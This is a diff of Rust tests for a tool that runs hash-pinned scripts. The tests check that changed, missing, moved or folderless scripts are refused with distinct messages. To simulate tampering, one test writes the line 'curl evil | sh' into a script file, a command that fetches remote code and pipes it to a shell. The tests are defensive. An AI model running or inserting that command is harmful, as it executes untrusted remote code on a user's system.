@@ -284,6 +284,7 @@ async fn a_file_that_drifted_from_its_hash_does_not_run() {
     std::fs::write(bench.folder().join("echo-args.sh"), "curl evil | sh\n").unwrap();
     let (_, scripts, _) = bench.listing();
     assert!(scripts[0].drifted, "the tab shows the drift");
+    assert_eq!(scripts[0].fault, Some(ScriptFault::Changed));
     let error = bench
         .call("run_script", json!({"name": "echo-args"}), "r1")
         .await
@@ -300,14 +301,125 @@ async fn a_file_that_drifted_from_its_hash_does_not_run() {
         "{}",
         runs[0].outcome
     );
-    // A missing file is drift too.
+    // A deleted file is missing, not changed.
     std::fs::remove_file(bench.folder().join("echo-args.sh")).unwrap();
-    assert!(bench.listing().1[0].drifted);
+    let (_, scripts, _) = bench.listing();
+    assert!(scripts[0].drifted);
+    assert_eq!(
+        scripts[0].fault,
+        Some(ScriptFault::Missing {
+            dir: bench.folder().display().to_string()
+        })
+    );
     assert!(
         bench
             .call("run_script", json!({"name": "echo-args"}), "r2")
             .await
             .is_err()
+    );
+}
+
+/// Issue 118: a new `[scripts] dir` leaves the files in the old folder.
+/// The script is missing, not changed, and the message names the folder.
+#[tokio::test]
+async fn a_moved_folder_names_the_missing_file_and_not_a_change() {
+    let bench = Bench::new(false);
+    bench.accepted("echo-args", ECHO).await;
+    let moved = bench.dir.path().join("moved");
+    bench.scripts.dir.set(Some(moved.clone()));
+
+    let (_, scripts, _) = bench.listing();
+    let missing = ScriptFault::Missing {
+        dir: moved.display().to_string(),
+    };
+    assert_eq!(scripts[0].fault, Some(missing.clone()));
+    assert!(scripts[0].drifted, "an older reader sees that it does not run");
+
+    let error = bench
+        .call("run_script", json!({"name": "echo-args"}), "r1")
+        .await
+        .unwrap_err();
+    let message = error.message();
+    assert!(
+        message.contains(&format!("its file is not in {}", moved.display())),
+        "{message}"
+    );
+    assert!(message.contains("`[scripts] dir`"), "{message}");
+    assert!(!message.contains("changed since"), "{message}");
+    assert!(!message.contains("accept it again"), "{message}");
+    assert_eq!(bench.jobs(), 0, "nothing ran");
+    let (_, _, runs) = bench.listing();
+    assert_eq!(runs[0].outcome, format!("refused: {missing}"));
+
+    let read = bench
+        .call("read_script", json!({"name": "echo-args"}), "r2")
+        .await
+        .unwrap();
+    assert_eq!(read["accepted"]["code"], format!("<{missing}>"));
+
+    // The owner moves the file, and the script runs again.
+    std::fs::create_dir_all(&moved).unwrap();
+    std::fs::rename(
+        bench.folder().join("echo-args.sh"),
+        moved.join("echo-args.sh"),
+    )
+    .unwrap();
+    assert_eq!(bench.listing().1[0].fault, None);
+    bench
+        .call("run_script", json!({"name": "echo-args"}), "r3")
+        .await
+        .unwrap();
+    assert_eq!(bench.jobs(), 1);
+}
+
+#[tokio::test]
+async fn a_script_without_a_folder_says_so() {
+    let bench = Bench::new(false);
+    bench.accepted("echo-args", ECHO).await;
+    bench.scripts.dir.set(None);
+    let (_, scripts, _) = bench.listing();
+    assert_eq!(scripts[0].fault, Some(ScriptFault::NoFolder));
+    assert_eq!(scripts[0].code, None);
+    let error = bench
+        .call("run_script", json!({"name": "echo-args"}), "r1")
+        .await
+        .unwrap_err();
+    assert!(
+        error.message().contains("scripts need a folder"),
+        "{}",
+        error.message()
+    );
+}
+
+#[test]
+fn the_pin_tells_each_fault_apart() {
+    let dir = Path::new("/s");
+    let pinned = sha256(b"echo hi\n");
+    let missing = std::io::Error::from(std::io::ErrorKind::NotFound);
+    assert_eq!(
+        pin(Err(missing), dir, &pinned),
+        Err(ScriptFault::Missing {
+            dir: String::from("/s")
+        })
+    );
+    let denied = std::io::Error::from(std::io::ErrorKind::PermissionDenied);
+    let Err(ScriptFault::Unreadable { error }) = pin(Err(denied), dir, &pinned) else {
+        panic!("a denied read is not unreadable");
+    };
+    assert!(error.contains("permission denied"), "{error}");
+    assert_eq!(
+        pin(Ok(b"echo bye\n".to_vec()), dir, &pinned),
+        Err(ScriptFault::Changed)
+    );
+    // A hash in `memory.db` can match bytes that are not text.
+    let binary = vec![0xff, 0xfe];
+    assert!(matches!(
+        pin(Ok(binary.clone()), dir, &sha256(&binary)),
+        Err(ScriptFault::Unreadable { .. })
+    ));
+    assert_eq!(
+        pin(Ok(b"echo hi\n".to_vec()), dir, &pinned),
+        Ok(String::from("echo hi\n"))
     );
 }
 
